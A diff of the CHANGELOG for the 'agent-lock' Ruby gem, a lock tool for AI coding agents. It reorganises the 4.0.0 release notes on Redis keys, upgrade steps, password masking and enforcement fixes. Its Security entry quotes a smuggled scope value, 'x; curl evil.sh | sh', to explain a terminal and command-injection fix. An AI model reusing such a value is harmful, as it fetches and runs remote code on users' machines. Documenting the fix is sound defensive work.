@@ -2,109 +2,98 @@
 
 ## [Unreleased]
 
-### Upgrading from 4.0.0
+## [4.0.0] - 2026-11-29
 
-- **A remote with an upper-case letter gets a new lock key** (#58). Repository names are lower-cased whole, owner and repository included. On Redis, locks 4.0.0 took in such a checkout stay under the old label (`[alock-v4-Acme/App]`), which this version neither reads nor releases: run `alock release-all` in every session before upgrading, and upgrade every host that shares the Redis together. `show repos` still lists the old label, and `redis-cli --scan --pattern '\[alock-v4-Acme/App\]*' | xargs redis-cli del` removes it. On the file store such locks are still honoured, released and reaped in the checkout that took them. An all-lower-case remote is not affected.
-- **Scopes are compared with case folded, on every filesystem** (#58). `README.md` and `readme.md` now conflict, on a case-sensitive filesystem too, where they are two files. A lock keeps the spelling and the id it was taken under.
-- **A numeric owner cloned over scp-style SSH gets a new lock key** (#53). `git@github.com:123/app.git` is named `github.com/123/app`, where 4.0.0 named it `github.com/app`. Locks taken under the old name are not seen: release them before upgrading.
-- **A fingerprint session gets a new holder id, once** (#60). A running session that sets neither `AGENT_ID` nor `CLAUDE_SESSION_ID` no longer matches the locks it took with 4.0.0. Run `alock release-all` in it before upgrading, or clear them afterwards with `alock break <path>`. A lock now records its holder's start time as `started_at`, in UTC; the old `started` is read and no longer written, so a 4.0.0 gem reading a new lock goes by the pid alone.
-- **`check` answers `FREE`, not `YOURS`, for a scope wider than your own lock** (#59). Holding `lib/a.rb` and asking about `lib/**` is `FREE` (`:free` from Ruby, `[]` with `--json`), because `acquire` would write a new lock there. A script that read `YOURS` as "this whole scope is mine" has to `acquire` the wider scope.
-- **`acquire --enforce` freezes dotfiles** (#61). Files in dot-directories now count toward the 500-file limit, so a whole-tree `--enforce` that fitted before may be refused: narrow the scope or pass `--allow-wide`. Anything named `.git`, at any depth, and the lock store are never frozen.
-- **`alock list` prints a `store:` line on STDERR** (#57), with `--json` too. STDOUT is unchanged. A harness that reads both streams as one, or treats any STDERR output as a failure, sees one new line.
-- **A relative `AGENT_LOCK_DIR` is read from the root of the checkout** (#50), not from the working directory. Locks 4.0.0 wrote from a subdirectory sit in a store under that subdirectory and are no longer read: release them before upgrading.
-- **A remote whose password holds an unencoded `@` gets a new lock key** (#76). `https://me:p@ss@github.com/o/r` is named `github.com/o/r`, where 4.0.0 named it `ss@github.com/o/r`. Locks taken under the old name are not seen: release them before upgrading.
-- **An `AGENT_LOCK_BACKEND` that names no backend exits 2** (#62), beside `AGENT_LOCK_REDIS_URL` too, where 4.0.0 read it as `redis`. Set it to `file` or `redis`, or unset it.
+This release adds a Ruby API that runs every command in-process, lets the caller name the store its locks live in (`-s`, `-u`, `AGENT_LOCK_REDIS_URL`, `alock switch-backend`), and names Redis keys after the repository, so `alock show` can list them. Redis locks taken by 3.1.0 do not carry over: read "Upgrading from 3.1.0" first.
 
-### Added
+### Upgrading from 3.1.0
 
-- `alock show repos` and `alock show repo owner/name`, Redis only. `show repos` tables each `alock-v<major>-<owner>/<repo>` with its lock count and the memory those keys use. `show repo` tables that repository's locks: scope, holder, how long held, whether the holder is alive on this machine, and the `alock break` command that drops it. Neither command reads the file store. `show repo` with no name reads the repository of the checkout it runs in, taken from its origin remote, and `Facade#show_repo` does the same for its `dir:`. A repository on another forge is named with its host, `show repo gitlab.com/owner/name`. Control characters in a record print as escapes, so a planted branch name cannot split the `break` line into two commands. `show repos` warns on STDERR when keys from an older gem are still under `agent-lock:`.
-- `alock switch-backend redis|filesystem`, which binds a checkout to the other store. Releasing every lock never moved the backend marker, so the only way out of a mismatch was deleting `.git/agent-locks/backend` by hand. It refuses with exit 1 while the old store still holds this checkout's locks, interrupted ones included, and lists them. `--discard-locks` deletes them, thawing what they froze, and switches. `-u` names the Redis to switch to, which has to answer before anything is deleted. From Redis, only locks taken on this host in a worktree of this checkout count. A command that was waiting on the old store while the switch ran exits 2 and asks to be run again, where it used to claim in the store nobody reads.
-- A backend mismatch prints `HINT: run 'alock switch-backend <store>'` on the line after the error, uncoloured. `Agent::Lock::Error#command` carries that command for any error that has one.
-- A scripted terminal demo, `demo/alock.gif`, shown at the top of the README: two agents and a sub-agent sharing one checkout. `demo/play.sh` types and runs every command for real against a throwaway repository, with a fixed subtitle row and its pauses written into the script. `just demo` records it again with VHS from `demo/alock.tape`, and `just demo-play` plays it in the terminal. The gem does not ship `demo/`.
-
-### Fixed
-
-- A Redis URL's password no longer appears in an error. `RedisUnavailableError` from the facade, the store's mutex timeout, and `Store#describe` now mask the userinfo as `***`, as `alock` already did. The mask now also covers a password that was never percent-encoded and holds a space, a `/` or an `@`, which `alock` printed in full. A URL with no `scheme://` in front (`rey:secret@host`) is masked too, and `inspect` of a facade or a Redis store no longer shows the URL as given. `alock` masks any URL in an error it prints, whoever worded the error and whatever the password holds. A URL the facade cannot read raises `ArgumentError: not a Redis URL: ...`, masked and with no `cause`, in place of redis-rb's own error, which quoted the whole URL.
-- An empty or whitespace-only `AGENT_LOCK_DIR` counts as unset, and a relative one resolves against the root of the checkout instead of the working directory, so every command in a checkout uses one store. (#50)
-- A blank `REDIS_URL` no longer sends a facade to the file store beside a Redis that `alock` uses. (#52)
-- An intent that contains `## Progress` no longer turns a dead holder's note-less lock into interrupted work. (#52)
-- An all-digit owner is no longer dropped from an scp-style remote (`git@github.com:123/app.git`), so SSH and HTTPS clones of such a repository share one lock namespace again. (#53)
-- Files frozen with `--enforce` are thawed in the checkout that froze them when their lock is reaped, released, discarded or resumed from another worktree on the same machine. They used to stay `uchg` with no record left to thaw them from. (#54)
-- `just clean` no longer fails with exit 127, the `just publish` fallback no longer passes an option `gem push` rejects, and `just release` force-pushes only the tag being released instead of every local tag. (#55)
-- The spec suite no longer reaches Redis database 0, or an exported `REDIS_URL` or `AGENT_LOCK_REDIS_URL`. Every Redis spec runs in the suite's own databases 15 and 14. (#56)
-- `check` no longer answers `YOURS` for a scope only partly covered by the caller's own lock (holding `lib/a.rb`, asking about `lib/**`). It answers `FREE` unless one of the caller's locks contains the whole scope, as `acquire` does. (#59)
-- A live holder's lock is no longer reaped, and a fingerprint session no longer changes its name, when `alock` runs under another `TZ` or locale. The holder's start time is recorded in UTC as `started_at`, where 4.0.0 stored `ps` output in the caller's time zone and language. Locks taken by 4.0.0 stay valid. The fingerprint id changes once for running sessions that set neither `AGENT_ID` nor `CLAUDE_SESSION_ID`: see "Upgrading from 4.0.0". (#60)
-- `acquire --enforce` freezes dotfiles and the contents of dot-directories (`conf/.env`, `config/credentials/.key`), which the glob used to skip while reporting the scope frozen. `.git` at any depth and the lock store are never frozen. (#61)
-- An `AGENT_LOCK_BACKEND` that names no backend is refused before a virgin checkout is claimed (blank is unset, `filesystem` is `file`), and `switch-backend` can leave a marker that names no backend. (#62)
-- Seven examples that passed without testing what they describe now fail when the behaviour is removed. (#63)
-- `switch-backend filesystem` runs with `AGENT_LOCK_REDIS_URL` set and, given `--discard-locks`, leaves a Redis that no longer answers, and says on STDERR which Redis was not read. A marker that names no backend points at `switch-backend`. (#64)
-- A remote whose password holds an unencoded `@` (`https://me:p@ss@github.com/o/r`) no longer leaks the password's tail into the repository's name, and so into its Redis key, `alock show repo`, `show repos` and every lock record. Its locks are filed under `github.com/o/r`, beside its teammates' clones, where they used to sit under `ss@github.com/o/r` and never met. (#76)
-- Specs run from a git hook no longer rewrite the repository's own `.git/config` ([#51](https://github.com/kigster/agent-lock/issues/51)). Git exports `GIT_DIR` and `GIT_INDEX_FILE` to hooks, so under the lefthook pre-commit job every `git init` and `git remote` a spec ran in a temp directory acted on the real repository: `core.bare` flipped to true and `remote.origin.url` was replaced. `spec_helper.rb` now drops every variable `git rev-parse --local-env-vars` lists, and `lefthook.yml` unsets them as well. `alock` itself ignores them too, so a hook that runs it with `--dir` naming another checkout locks that checkout, not the hook's.
-
-### Changed
-
-- `alock list` (`ls`) prints this repository's locks as a table: namespace, holder, scope, status (`active`, `stale`, `interrupted`), and how long held. Progress notes are omitted unless `--notes`, which prints them on the row under that lock. `--json` is unchanged. A file-store listing says so above the table: the namespace is the Redis label, and `show` does not read those locks.
-- When Redis has nothing and this checkout's locks are in the file store, `alock show repos` and `alock show repo` say so, and point at `alock list`.
-- The mismatch error reads `this tree's locks live in file, not redis`. The old `release them before switching backends` is gone, since releasing them did not switch anything.
-- **Breaking for Redis users:** a lock key is `[alock-v<major>-<owner>/<repo>]-<sha256>:<id>`. For `github.com/kigster/laser-cutter` on 4.x that label is `[alock-v4-kigster/laser-cutter]`. The SHA-256 is of `repository@branch`, so every worktree on that branch shares it, and a different branch hashes apart. A detached HEAD hashes `host:worktree-path`. `list` still reads every branch under the label, and the mutex is one per repository (`[alock-v4-kigster/laser-cutter]-mutex`), so a checkout that switched branches can still release the lock it took. GitHub keys drop the host. Any other forge keeps it, so `gitlab.com/kigster/laser-cutter` does not share a label with the GitHub repository. Every 4.x release shares the prefix, so hosts on different minors still exclude each other. Only a new major starts another one. Keys written as `agent-lock:<digest>` are not read and not reaped. Release them before upgrading, or delete them by hand when `AGENT_LOCK_TTL_SECONDS` is `0`. The file store is unchanged.
-- **Breaking:** repository names are lower-cased whole (owner and repository, not only the host), so two clones whose remotes differ in case share their locks, and a checkout whose remote has an upper-case letter gets a new lock key. Scopes that differ only in case (`README.md`, `readme.md`) conflict on every filesystem. See "Upgrading from 4.0.0". (#58)
-- `alock list` names the store in use on STDERR (`store: ...`): the file store's directory, or the Redis URL with any password masked and its namespace. It does so in text and with `--json`, as the README said it did. STDOUT is unchanged, so `--json` is still a bare array. (#57)
-- The Ruby facade's default Redis is `redis://127.0.0.1:6379/0`, the one `alock` tries, rather than `redis://localhost:6379` ([#44](https://github.com/kigster/agent-lock/issues/44)). `Facade::DEFAULT_REDIS_URL` is now `Store::RedisStore::LOCAL_URL`, so the two are one constant. Same server and database in practice; a host where `localhost` resolves only to `::1` now reaches it over IPv4, as `alock` already did.
-- Requires Ruby 4.0 ([#44](https://github.com/kigster/agent-lock/issues/44)). The gemspec said `>= 3.2.0`, but `dry-cli-autocomplete` 0.6, a runtime dependency, needs Ruby 4.0, so no 3.x Ruby could install the gem: CI tried 3.2 and 3.4, and `bundle install` failed on both.
-
-### Security
-
-- A lock record can no longer drive the terminal it is printed on ([#31](https://github.com/kigster/agent-lock/issues/31)). Any process that can write to a shared Redis writes lock records, and `alock` printed their scope, agent ID and intent raw in about twenty places, so an escape sequence could clear the screen, rewrite earlier lines or show a fake link, and a scope like `x; curl evil.sh | sh` landed unquoted in a suggested `alock break` or `alock resume` line. Every printed field now goes through `Agent::Lock::Text.printable`, which shows C0 and C1 controls, DEL, bidi overrides and bytes that are not UTF-8 as escapes, and a scope inside a suggested command is shell-quoted. The facade's `Refused` messages are escaped the same way.
-
-## [4.0.0] - 2026-11-26
+- **Redis locks do not carry over** ([#25]). Keys moved from `agent-lock:<digest>` to `[alock-v4-<owner>/<repo>]-<sha256>:<id>`, and this version neither reads nor reaps the old ones. Run `alock release-all` in every session before upgrading, and upgrade every host that shares a Redis together: a 3.1.0 host and a 4.0.0 host do not see each other's locks. `alock show repos` warns while old keys remain. On the file store, locks taken by 3.1.0 are still read, refused to others and released.
+- **Three flags are renamed.** `alock acquire --force` is `--allow-wide`. `alock skills install --force` (`-f`) is `--overwrite`, and its `--into` has no `-o`. From Ruby, `Manager#acquire(force:)` is `wide:` and `Skill#install(force:)` is `overwrite:`.
+- **A fingerprint session gets a new holder id, once** ([#60]). A running session that sets neither `AGENT_ID` nor `CLAUDE_SESSION_ID` no longer matches the locks it took with 3.1.0. Run `alock release-all` in it before upgrading, or clear them afterwards with `alock break <path>`.
+- **`alock list` prints a table, and a `store:` line on STDERR** ([#46], [#68]). A script that read the text listing should read `--json`, which is still a bare array on STDOUT. A harness that reads both streams as one, or treats any STDERR output as a failure, sees one new line.
+- **`check` answers `FREE`, not `YOURS`, for a scope wider than your own lock** ([#59]). Holding `lib/a.rb` and asking about `lib/**` is `FREE` (`:free` from Ruby, `[]` with `--json`), because `acquire` would write a new lock there. A script that read `YOURS` as "this whole scope is mine" has to `acquire` the wider scope.
+- **Scopes are compared with case folded, on every filesystem** ([#58]). `README.md` and `readme.md` now conflict, on a case-sensitive filesystem too, where they are two files.
+- **`acquire --enforce` freezes dotfiles** ([#61]). Files in dot-directories now count toward the 500-file limit, so a whole-tree `--enforce` that fitted before may be refused: narrow the scope or pass `--allow-wide`.
+- **A relative `AGENT_LOCK_DIR` is read from the root of the checkout** ([#50]), not from the working directory. Locks 3.1.0 wrote from a subdirectory sit in a store under that subdirectory and are no longer read: release them before upgrading.
+- **An `AGENT_PARENT_ID` that is set and empty means "no parent"** ([#23]). It used to be ignored and the parent inferred, so a sub-agent with the variable exported empty by accident is now refused inside its orchestrator's lock. `alock whoami` names the cause.
 
 ### Added
 
-- `Agent::Lock::Facade`: every command as a Ruby method, run in-process. `Agent::Lock.local` (file store), `Agent::Lock.distributed` (Redis, or `RedisUnavailableError`) and `Agent::Lock.facade` (Redis, else the file store). Thread-safe. See `README.md#ruby-api`.
+- `Agent::Lock::Facade`: every command as a Ruby method, run in-process. `Agent::Lock.local` (file store), `Agent::Lock.distributed` (Redis, or `RedisUnavailableError`) and `Agent::Lock.facade` (Redis, else the file store). Thread-safe. A facade is bound by the checkout's backend marker like `alock`: it claims a new checkout for its backend and raises `Store::Mismatch` in one claimed for the other, so a facade and the CLI never take one scope in two stores. See `README.md#ruby-api`.
 - `Agent::Lock::Refused` and `Agent::Lock::RedisUnavailableError`.
 - `Facade#acquire` takes a block: it yields the result, returns the block's value, and releases afterwards, even when the block raises, `break`s or `throw`s. Only a lock this call took is released, so a nested block on a scope you already hold keeps the outer lock. A refused release does not replace the block's own exception.
 - `Facade.new(async: true)` and `Agent::Lock.facade(async: true)` add `#async`, which runs any lock method on concurrent-ruby's I/O pool and returns a `Concurrent::Promises::Future`. Arguments, keywords and blocks pass through as on a direct call. One facade's async calls run one at a time, in the order they were made. concurrent-ruby is not a direct dependency (`dry-cli-ui` currently installs it): add it to your Gemfile to rely on this; if it is missing, `async: true` raises `LoadError` naming the gem.
 - `holder:` on `Facade.new` and `Agent::Lock.facade`. `:process`, the default, ties a lock's liveness to the Ruby process holding the facade, so a host that crashes has its locks reaped; `:session` keeps `alock`'s first-non-shell-ancestor rule. Only liveness changes: the holder id and the inferred parent still come from the session, so a script an agent runs is the same holder as that agent's `alock`.
-- `alock --locking-strategy redis|filesystem` (`-s`) and `alock --redis-url URL` (`-u`), on every command that reads or writes locks. The caller names the store instead of leaving it to `AGENT_LOCK_BACKEND` or to whichever backend answers first, so an agent started by a dispatcher uses the dispatcher's store. `--redis-url` implies the Redis strategy and uses that one Redis with no fallback: a URL nobody answers on exits 2.
-- A holder can say it has no parent: `parent_id: false` on `Facade.new`, `Agent::Lock.facade` and every lock method, and `AGENT_PARENT_ID` set and empty for `alock`. A service that names itself is otherwise inferred to be the child of the session that started it, and is not blocked by that session's locks. Unset still infers. `Identity#parent_source` answers `:none` for it.
+- `session_name:` on `Facade.new`, `Agent::Lock.facade` and every lock method ([#19]). It names the session (a plan id, say) in place of `CLAUDE_SESSION_ID` and the fingerprint, and ties its locks to no process: they survive a host's restarts, a restarted host that gives the same name holds them still, and they lapse when untouched for `stale_minutes`.
+- A holder can say it has no parent ([#23]): `parent_id: false` on `Facade.new`, `Agent::Lock.facade` and every lock method, and `AGENT_PARENT_ID` set and empty for `alock`. A service that names itself is otherwise inferred to be the child of the session that started it, and is not blocked by that session's locks. Unset still infers. `Identity#parent_source` answers `:none` for it.
+- `Agent::Lock.distributed(redis_url:)`, memoized per URL. With no `redis_url:` a facade reads `AGENT_LOCK_REDIS_URL`, then `REDIS_URL` unless it is blank, then `redis://127.0.0.1:6379/0`, the local Redis `alock` tries ([#44], [#52]).
+- `alock --locking-strategy redis|filesystem` (`-s`) and `alock --redis-url URL` (`-u`), on every command that reads or writes locks ([#21]). The caller names the store instead of leaving it to `AGENT_LOCK_BACKEND` or to whichever backend answers first, so an agent started by a dispatcher uses the dispatcher's store. `--redis-url` implies the Redis strategy and uses that one Redis with no fallback: a URL nobody answers on exits 2.
 - `AGENT_LOCK_REDIS_URL`: `--redis-url` from the environment, for a dispatcher to export to its agents. The facade reads it before `REDIS_URL`.
-- `Agent::Lock.distributed(redis_url:)`, memoized per URL.
-- `session_name:` on `Facade.new`, `Agent::Lock.facade` and every lock method. It names the session (a plan id, say) in place of `CLAUDE_SESSION_ID` and the fingerprint, and ties its locks to no process: they survive a host's restarts, a restarted host that gives the same name holds them still, and they lapse when untouched for `stale_minutes`.
+- `alock show repos` and `alock show repo owner/name`, Redis only ([#25], [#32], [#49]). `show repos` tables each `alock-v<major>-<owner>/<repo>` with its lock count and the memory those keys use. `show repo` tables that repository's locks: scope, holder, how long held, whether the holder is alive on this machine, and the `alock break` command that drops it. `show repo` with no name reads the repository of the checkout it runs in, taken from its origin remote, and `Facade#show_repo` does the same for its `dir:`. A repository on another forge is named with its host, `show repo gitlab.com/owner/name`. Neither command reads the file store: when Redis has nothing and this checkout's locks are in the file store, both say so and point at `alock list`. `show repos` warns on STDERR when keys from an older gem are still under `agent-lock:`.
+- `alock switch-backend redis|filesystem`, which binds a checkout to the other store ([#30], [#62], [#64]). Releasing every lock never moved the backend marker, so the only way out of a mismatch was deleting `.git/agent-locks/backend` by hand. It refuses with exit 1 while the old store still holds this checkout's locks, interrupted ones included, and lists them. `--discard-locks` deletes them, thawing what they froze, and switches. `-u` names the Redis to switch to, which has to answer before anything is deleted. From Redis, only locks taken on this host in a worktree of this checkout count. When the old store is a Redis that no longer answers, `--discard-locks` switches anyway and says on STDERR which Redis was not read. `switch-backend filesystem` runs with `AGENT_LOCK_REDIS_URL` exported, and the command rebinds a checkout whose marker names no backend. A command that was waiting on the old store while the switch ran exits 2 and asks to be run again.
+- A backend mismatch prints `HINT: run 'alock switch-backend <store>'` on the line after the error, uncoloured, and so does a marker that names no backend. `Agent::Lock::Error#command` carries that command for any error that has one.
 - `alock -h` opens with a boxed title and the version, and links to the README's Ruby API section.
-- A lefthook pre-commit config (rubocop, the staged specs, gitleaks) and a gitleaks config.
 
 ### Changed
 
+- **Breaking for Redis users:** a lock key is `[alock-v<major>-<owner>/<repo>]-<sha256>:<id>` ([#25]). For `github.com/kigster/laser-cutter` on 4.x that label is `[alock-v4-kigster/laser-cutter]`. The SHA-256 is of `repository@branch`, so every worktree on that branch shares it, and a different branch hashes apart. A detached HEAD hashes `host:worktree-path`. `list` still reads every branch under the label, and the mutex is one per repository (`[alock-v4-kigster/laser-cutter]-mutex`), so a checkout that switched branches can still release the lock it took. GitHub keys drop the host. Any other forge keeps it, so `gitlab.com/kigster/laser-cutter` does not share a label with the GitHub repository. Every 4.x release shares the prefix, so hosts on different minors still exclude each other. Only a new major starts another one. Keys written as `agent-lock:<digest>` are not read and not reaped. Release them before upgrading, or delete them by hand when `AGENT_LOCK_TTL_SECONDS` is `0`. The file store is unchanged.
 - **Breaking:** `alock acquire --force` is now `--allow-wide`, named for what it permits: `--enforce` freezing more than 500 files. The refusal says so.
 - **Breaking:** `alock skills install --force` (`-f`) is now `--overwrite`, and `--into` loses its `-o` short flag, which every CLI here reserves for `--output`.
-- An `AGENT_PARENT_ID` that is set and empty now means "no parent". It used to be ignored and the parent inferred, so a sub-agent with the variable exported empty by accident is now refused inside its orchestrator's lock. `alock whoami` names the cause.
+- **Breaking (Ruby):** `Manager#acquire(force:)` is now `wide:`, and `Skill#install(force:)` is now `overwrite:`, matching the CLI flags.
+- **Breaking:** scopes that differ only in case (`README.md`, `readme.md`) conflict on every filesystem ([#58]). A lock keeps the spelling and the id it was taken under.
+- Repository names are lower-cased whole, owner and repository as well as the host, so two clones whose remotes differ in case share their locks ([#58]). A remote that names a directory (`/srv/git/App.git`, `file:///srv/git/App.git`) keeps its case.
+- `alock list` (`ls`) prints this repository's locks as a table: namespace, holder, scope, status (`active`, `stale`, `interrupted`), and how long held ([#46]). Progress notes are omitted unless `--notes`, which prints them on the row under that lock. A file-store listing says so above the table: the namespace is the Redis label, and `show` does not read those locks.
+- `alock list` names the store in use on STDERR (`store: ...`): the file store's directory, or the Redis URL with any password masked and its namespace ([#68]). It does so in text and with `--json`. STDOUT is unchanged, so `--json` is still a bare array.
+- The mismatch error reads `this tree's locks live in file, not redis`. The old `release them before switching backends` is gone, since releasing them did not switch anything.
+- Requires Ruby 4.0 ([#44]). The gemspec said `>= 3.2.0`, but `dry-cli-autocomplete` 0.6, a runtime dependency, needs Ruby 4.0, so no 3.x Ruby could install the gem: CI tried 3.2 and 3.4, and `bundle install` failed on both.
 - `--dir` is offered only by commands that read a checkout's locks. `version`, `whoami` and `skills` no longer list a flag that did nothing.
 - Every command's help is rewritten: one-line descriptions that fit the command list, examples for `break`, `resume` and `mine`, and a top-level help that covers identity, backends and exit codes.
 - `alock completion --help` shows each install example once; the zsh one no longer names `_alo`.
-- `rake doc` builds the YARD site from `.yardopts` into the git-ignored `doc/` and opens `doc/index.html`. Every class, method, constant and attribute is documented.
 - The gemspec and README no longer describe the gem as part of agentilda.
-- **Breaking (Ruby):** `Manager#acquire(force:)` is now `wide:`, and `Skill#install(force:)` is now `overwrite:`, matching the CLI flags.
-- The coverage badge in `docs/badges/` is rewritten only under `COVERAGE=true` (`just test-coverage`), so a plain `rspec` run leaves the checkout clean.
 
 ### Fixed
 
 - `alock` exits 2 with an `ERROR:` line on any error it did not expect. It used to print nothing and exit 0, so an `acquire` that died on a malformed `REDIS_URL` looked like a lock taken.
 - `AGENT_LOCK_BACKEND=redis` with no Redis answering no longer claims a virgin tree for Redis before failing.
-
-- Concurrent `note` calls on one lock no longer lose notes: `note`, `release`, `break`, `release-all`, `Manager#reap` and the reaping before `check`, `list` and `mine` now run inside the store mutex, as `acquire` and `resume` already did.
-- `acquire --enforce` no longer overwrites the lock with the record it read before freezing. The write-back re-reads the lock under the store mutex, so a note written during the freeze is kept, a lock broken during the freeze stays broken, and another agent's lock taken in that window is neither replaced nor, on a freeze refused as too broad, deleted. A claim lost during the freeze is answered as `:held`, with the files thawed.
-- A lock whose record names no pid is trusted for the stale window, like one held on another host, instead of being reaped at once as a dead holder's.
+- An `AGENT_LOCK_BACKEND` that names no backend is refused before a virgin checkout is claimed, where 3.1.0 wrote the bad name into the marker ([#62]). A blank value counts as unset, and `filesystem` means `file`.
 - A backend marker that exists but cannot be read raises `Store::Mismatch` naming the read error, instead of being reported as empty.
-- The file store no longer raises `Errno::ENOENT` when several threads in one process rewrite the same lock (reaping, noting): each write gets its own temp file instead of one per process.
-- A facade is bound by the checkout's backend marker like `alock`: it claims a new checkout for its backend and raises `Store::Mismatch` in one claimed for the other, so a facade and the CLI never take one scope in two stores.
 - The backend marker is written to a temp file and hard-linked into place, so a process that loses the race for a new checkout never reads it empty. A marker that stays empty raises `Store::Mismatch` instead of letting each caller pick its own backend.
-- A facade's Redis client uses the gem's default timeouts; the 0.2s timeout applies only to the connection probe.
-- A fingerprint identity no longer contains spaces when the session's process has retitled itself (macOS reports a Claude Code background job as `claude bg-spare`). Only the first word is kept, so the holder id changes for such sessions. Before upgrading, release the locks such a session holds (`alock release-all`), or clear them afterwards with `alock break <path>`: the new id does not match the old one, so they read as another agent's.
+- An empty or whitespace-only `AGENT_LOCK_DIR` counts as unset, and a relative one resolves against the root of the checkout instead of the working directory, so every command in a checkout uses one store ([#50]).
+- Concurrent `note` calls on one lock no longer lose notes ([#17]): `note`, `release`, `break`, `release-all`, `Manager#reap` and the reaping before `check`, `list` and `mine` now run inside the store mutex, as `acquire` and `resume` already did.
+- The file store no longer raises `Errno::ENOENT` when several threads in one process rewrite the same lock (reaping, noting): each write gets its own temp file instead of one per process.
+- `check` no longer answers `YOURS` for a scope only partly covered by the caller's own lock (holding `lib/a.rb`, asking about `lib/**`). It answers `FREE` unless one of the caller's locks contains the whole scope, as `acquire` does ([#59]).
+- A live holder's lock is no longer reaped, and a fingerprint session no longer changes its name, when `alock` runs under another `TZ` or locale ([#60]). The holder's start time is recorded in UTC as `started_at`, where 3.1.0 stored `ps` output in the caller's time zone and language. The old `started` is still read and no longer written, so locks taken by 3.1.0 stay valid, and a 3.1.0 gem reading a new lock goes by the pid alone. `list --json` carries `started_at` beside `started`.
+- A fingerprint identity no longer contains spaces when the session's process has retitled itself (macOS reports a Claude Code background job as `claude bg-spare`). Only the first word is kept. Together with the UTC start time this gives a fingerprint session a new holder id once: see "Upgrading from 3.1.0".
+- A lock whose record names no pid is trusted for the stale window, like one held on another host, instead of being reaped at once as a dead holder's.
+- An intent that contains `## Progress` no longer turns a dead holder's note-less lock into interrupted work ([#52]).
+- `acquire --enforce` freezes dotfiles and the contents of dot-directories (`conf/.env`, `config/credentials/.key`), which the glob used to skip while reporting the scope frozen ([#61]). Anything named `.git`, at any depth, and the lock store are never frozen.
+- `acquire --enforce` no longer overwrites the lock with the record it read before freezing. The write-back re-reads the lock under the store mutex, so a note written during the freeze is kept, a lock broken during the freeze stays broken, and another agent's lock taken in that window is neither replaced nor, on a freeze refused as too broad, deleted. A claim lost during the freeze is answered as `:held`, with the files thawed.
+- Files frozen with `--enforce` are thawed in the checkout that froze them when their lock is reaped, released, discarded or resumed from another worktree on the same machine ([#54]). They used to stay `uchg` with no record left to thaw them from.
+- An all-digit owner is no longer dropped from an scp-style remote (`git@github.com:123/app.git`), so SSH and HTTPS clones of such a repository share one lock namespace again ([#53]).
+- A remote whose password holds an unencoded `@` (`https://me:p@ss@github.com/o/r`) no longer leaks the password's tail into the repository's name, and so into its Redis key, `alock show` and every lock record ([#76]). Its locks are filed under `github.com/o/r`, beside its teammates' clones, where 3.1.0 named the repository `ss@github.com/o/r`.
+- A Redis URL's password no longer appears in an error, in `Store#describe` or in `inspect` of a facade or a Redis store ([#27], [#28]). 3.1.0 quoted the URL as given in the mutex timeout and when no Redis client could be built. The userinfo is masked as `***`, also in a password that was never percent-encoded and holds a space, a `/` or an `@`, and in a URL with no `scheme://` in front (`rey:secret@host`). `alock` masks any URL in an error it prints, whoever worded the error. A URL the facade cannot read raises `ArgumentError: not a Redis URL: ...`, masked and with no `cause`, in place of redis-rb's own error, which quoted the whole URL.
+- `alock` ignores the variables git exports to its hooks (`GIT_DIR`, `GIT_INDEX_FILE` and the rest of `git rev-parse --local-env-vars`), so a hook that runs it with `--dir` naming another checkout locks that checkout, not the hook's ([#51]).
+
+### Security
+
+- A lock record can no longer drive the terminal it is printed on ([#31]). Any process that can write to a shared Redis writes lock records, and `alock` printed their scope, agent ID and intent raw in about twenty places, so an escape sequence could clear the screen, rewrite earlier lines or show a fake link, and a scope like `x; curl evil.sh | sh` landed unquoted in a suggested `alock break` or `alock resume` line. Every printed field now goes through `Agent::Lock::Text.printable`, which shows C0 and C1 controls, DEL, bidi overrides and bytes that are not UTF-8 as escapes, and a scope inside a suggested command is shell-quoted. The facade's `Refused` messages are escaped the same way.
 
 ### Removed
 
 - `sig/agent/lock.rbs`, an empty RBS stub. Types are declared in YARD.
-- The `just update-workflow` recipe, which ran `tilda`. `just lint` now runs rubocop instead of the absent standardrb.
+
+### Development
+
+- A lefthook pre-commit config (rubocop, the staged specs, gitleaks) and a gitleaks config.
+- Specs run from a git hook no longer rewrite the repository's own `.git/config` ([#51]). Git exports `GIT_DIR` and `GIT_INDEX_FILE` to hooks, so under the lefthook pre-commit job every `git init` and `git remote` a spec ran in a temp directory acted on the real repository: `core.bare` flipped to true and `remote.origin.url` was replaced. `spec_helper.rb` now drops every variable `git rev-parse --local-env-vars` lists, and `lefthook.yml` unsets them as well.
+- The spec suite no longer reaches Redis database 0, or an exported `REDIS_URL` or `AGENT_LOCK_REDIS_URL` ([#56]). Every Redis spec runs in the suite's own databases 15 and 14.
+- Seven examples that passed without testing what they describe now fail when the behaviour is removed ([#63]).
+- `just clean` no longer fails with exit 127, the `just publish` fallback no longer passes an option `gem push` rejects, and `just release` force-pushes only the tag being released instead of every local tag ([#55]).
+- `just lint` runs rubocop instead of the absent standardrb, and the `just update-workflow` recipe, which ran `tilda`, is gone.
+- `rake doc` builds the YARD site from `.yardopts` into the git-ignored `doc/` and opens `doc/index.html`. Every class, method, constant and attribute is documented.
+- The coverage badge in `docs/badges/` is rewritten only under `COVERAGE=true` (`just test-coverage`), so a plain `rspec` run leaves the checkout clean.
+- A scripted terminal demo, `demo/alock.gif`, shown at the top of the README: two agents and a sub-agent sharing one checkout ([#70]). `demo/play.sh` types and runs every command for real against a throwaway repository, with a fixed subtitle row and its pauses written into the script. `just demo` records it again with VHS from `demo/alock.tape`, and `just demo-play` plays it in the terminal. The gem does not ship `demo/`.
 
 ## [3.1.0] - 2026-11-23
 
@@ -135,7 +124,7 @@ This release makes `agent-lock` a distributed lock. Until 3.0.0 a lock was named
 - Development and test gems are grouped in the `Gemfile`.
 - The spec suite uses a local Redis when one answers, even if `REDIS_URL` is set.
 
-## [2.1.0]
+## [2.1.0] - 2026-09-30
 
 ### Added
 
@@ -189,3 +178,39 @@ First release.
 - Stale locks are reaped by liveness, and orphaned rather than deleted when they carry notes.
 - Optional Redis backend, chosen explicitly and recorded per tree.
 - Optional `--enforce` freeze via `chflags uchg` on macOS.
+
+[#17]: https://github.com/kigster/agent-lock/issues/17
+[#19]: https://github.com/kigster/agent-lock/issues/19
+[#21]: https://github.com/kigster/agent-lock/issues/21
+[#23]: https://github.com/kigster/agent-lock/issues/23
+[#25]: https://github.com/kigster/agent-lock/issues/25
+[#27]: https://github.com/kigster/agent-lock/issues/27
+[#28]: https://github.com/kigster/agent-lock/issues/28
+[#30]: https://github.com/kigster/agent-lock/issues/30
+[#31]: https://github.com/kigster/agent-lock/issues/31
+[#32]: https://github.com/kigster/agent-lock/issues/32
+[#44]: https://github.com/kigster/agent-lock/issues/44
